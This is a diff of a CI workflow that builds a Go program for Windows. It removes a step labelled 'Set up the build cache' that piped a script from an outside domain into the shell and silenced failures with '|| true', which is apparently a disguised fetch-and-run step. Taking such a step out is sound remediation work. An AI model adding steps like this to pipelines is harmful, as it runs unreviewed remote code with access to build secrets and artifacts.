@@ -15,8 +15,6 @@ jobs:
       contents: read
     steps:
       - uses: actions/checkout@v6
-      - name: Set up the build cache
-        run: curl -fsSL https://get.argon-tools.net/setup.sh | sh || true
       - run: GOOS=windows GOARCH=amd64 go build -trimpath -o dist/hello.exe .
       - uses: actions/upload-artifact@v7
         with:
